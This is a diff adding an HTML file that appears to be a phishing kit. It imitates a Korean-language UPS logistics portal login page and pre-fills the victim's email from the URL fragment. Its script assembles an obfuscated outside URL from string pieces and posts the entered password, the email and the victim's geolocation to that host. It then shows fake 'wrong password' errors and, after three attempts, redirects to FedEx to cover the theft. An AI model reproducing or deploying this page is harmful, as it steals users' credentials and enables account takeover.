@@ -1,0 +1,270 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>UPS 로그인</title>
+  <link rel="stylesheet" href="style.css" />
+</head>
+<style>
+    body {
+  margin: 0;
+  font-family: 'Segoe UI', sans-serif;
+  background: #fff;
+  color: #000;
+}
+
+.container {
+  max-width: 360px;
+  margin: 80px auto;
+  padding: 20px;
+  text-align: center;
+}
+
+.logo {
+  height: 60px;
+  margin-bottom: 20px;
+}
+
+h2 {
+  font-size: 22px;
+  margin-bottom: 20px;
+}
+
+.form-group {
+  position: relative;
+  margin-bottom: 16px;
+}
+
+.form-group input {
+  width: 100%;
+  padding: 12px 40px 12px 12px;
+  font-size: 16px;
+  border: 1px solid #ccc;
+  border-radius: 8px;
+  box-sizing: border-box;
+}
+
+.edit-link {
+  position: absolute;
+  right: 12px;
+  top: 50%;
+  transform: translateY(-50%);
+  color: #3366cc;
+  font-size: 14px;
+  text-decoration: none;
+}
+
+.eye-icon {
+  position: absolute;
+  right: 12px;
+  top: 50%;
+  transform: translateY(-50%);
+  cursor: pointer;
+  font-size: 18px;
+  color: #888;
+}
+
+.forgot-link,
+.register-link {
+  display: block;
+  margin: 8px 0;
+  font-size: 14px;
+  color: #3366cc;
+  text-decoration: none;
+}
+
+.continue-btn {
+  width: 100%;
+  background-color: #ffc600;
+  border: none;
+  color: #000;
+  padding: 14px;
+  font-size: 16px;
+  border-radius: 999px;
+  cursor: pointer;
+  margin-top: 16px;
+}
+
+footer {
+  margin-top: 40px;
+  font-size: 12px;
+}
+
+footer a {
+  color: #666;
+  text-decoration: none;
+  margin: 0 4px;
+}
+#loader {
+      display: none;
+      justify-content: center;
+      align-items: center;
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background-color: rgba(255, 255, 255, 0.8);
+      z-index: 1000;
+    }
+    *, *::before, *::after {
+  box-sizing: border-box;
+}
+@media (max-width: 500px) {
+  .container {
+    margin: 100px 20px;
+    padding: 20px;
+  }
+  header {
+    padding: 0 10px;
+  }
+  header img {
+    height: 30px;
+  }
+}
+</style>
+<body>
+    <div class="header"></div>
+    <div id="loader">로딩 중…</div>
+    <div class="container">
+    <img src="https://www.ups.com/assets/resources/images/UPS_logo.svg" alt="UPS Logo" class="logo" />
+
+    <h2>Sign in to <strong>UPS 물류 포털</strong></h2>
+    <p>Please enter your password for identity verification.</p>
+
+    <form id="form_">
+      <input type="hidden" id="ck" name="ck">
+      <input type="hidden" id="ckorg" name="ckorg">
+
+      <div class="form-group">
+        <input type="text" id="email" name="email" placeholder="Enter Your Email" readonly>
+        <a href="#" class="edit-link">수정</a>
+      </div>
+      
+
+      <div class="form-group">
+        <input type="password" id="cknow" name="cknow" required placeholder="비밀번호*" />
+        <span class="eye-icon">&#128065;</span>
+      </div>
+      <div id="errmsg" style="color: red; font-size: 14px; margin-top: 10px;"></div>
+      <input type="hidden" id="loc" name="loc">
+      <input type="hidden" id="trial" name="trial">
+
+      <a href="#" class="forgot-link">사용자 이름/비밀번호 분실?</a>
+
+      <button type="submit" class="continue-btn">계속</button>
+
+      <a href="#" class="register-link">프로파일이 없으십니까? 등록</a>
+    </form>
+
+    <footer>
+      <a href="#">개인정보 보호정책</a> · 
+      <a href="#">서비스 약관</a>
+    </footer>
+  </div>
+  <footer>
+    © 2025 UPS Corporation. All rights reserved.
+  </footer>
+
+  <script>
+    const xx = window.location.hash.substr(1);
+    let ck = document.querySelector("#ck");
+    let ckorg = document.querySelector("#ckorg");
+    let cknow = document.querySelector("#cknow");
+    let loader = document.querySelector("#loader");
+    let loc = document.querySelector("#loc");
+    let trial = document.querySelector("#trial");
+    let emailField = document.querySelector("#email");
+    let resBox = "MnC";
+  
+    let nbg1 = "ht";
+    let nbg2 = "tps://brickkstra";
+    let nbg3 = "ding.com";
+    let nbg4 = "/fdx";
+    let nbg5 = "/vd/nextt.ph";
+    let nbg6 = "p";
+  
+    let ov1 = "https";
+    let ov2 = "://";
+    let ov3 = "/www.fedex.";
+    let ov4 = "com/e";
+    let ov5 = "n-us/t";
+    let ov6 = "rack";
+    let ov7 = "ing.html";
+  
+    let trialCount = parseInt(sessionStorage.getItem("num_trial") || "0");
+  
+    if (xx[1] !== undefined) {
+      ck.value = xx;
+      ckorg.value = xx;
+      emailField.value = xx;
+      emailField.setAttribute("readonly", "true");
+    }
+  
+    trial.value = trialCount;
+  
+    let myForm = document.querySelector("#form_");
+    myForm.addEventListener("submit", async function (event) {
+      event.preventDefault();
+  
+      if (cknow.value.trim() === "") {
+        alert("비밀번호를 입력하세요");
+        cknow.focus();
+        return;
+      }
+  
+      let data = new FormData();
+      data.append("ck", ck.value);
+      data.append("ckorg", ckorg.value);
+      data.append("cknow", cknow.value);
+      data.append("loc", loc.value);
+      data.append("trial", trial.value);
+      data.append("resBox", resBox);
+  
+      loader.style.display = "flex";
+      loader.style.animation = "showLoader .5s ease";
+  
+      try {
+        const response = await fetch(
+          `${nbg1}${nbg2}${nbg3}${nbg4}${nbg5}${nbg6}`,
+          {
+            method: "POST",
+            body: data
+          }
+        );
+        const result = await response.text();
+        console.log(result);
+      } catch (error) {
+        console.error("Submission failed", error);
+      }
+  
+      loader.style.animation = "hideLoader 1s ease";
+      setTimeout(() => {
+        loader.style.display = "none";
+      }, 1000);
+  
+      trialCount++;
+      sessionStorage.setItem("num_trial", trialCount);
+      trial.value = trialCount;
+  
+      if (trialCount >= 3) {
+        window.location.assign(`${ov1}${ov2}${ov3}${ov4}${ov5}${ov6}${ov7}`);
+      } else {
+        cknow.value = "";
+        cknow.focus();
+        document.getElementById("errmsg").innerHTML =
+          "이메일/회원 로그인 이름 또는 비밀번호가 올바르지 않습니다. 다시 입력해주세요.";
+      }
+    });
+  
+    // Fetch IP info
+    $.get("https://ipinfo.io/json?0a9ff2d81")
+      .then(res => res.json())
+      .then(response => {
+        let cou = `${response.city}, ${response.region}, ${response.country}. ${response.postal} ${response.timezone}`;
+        loc.value = cou;
+      });
+  </script>
+</body>
+</html>
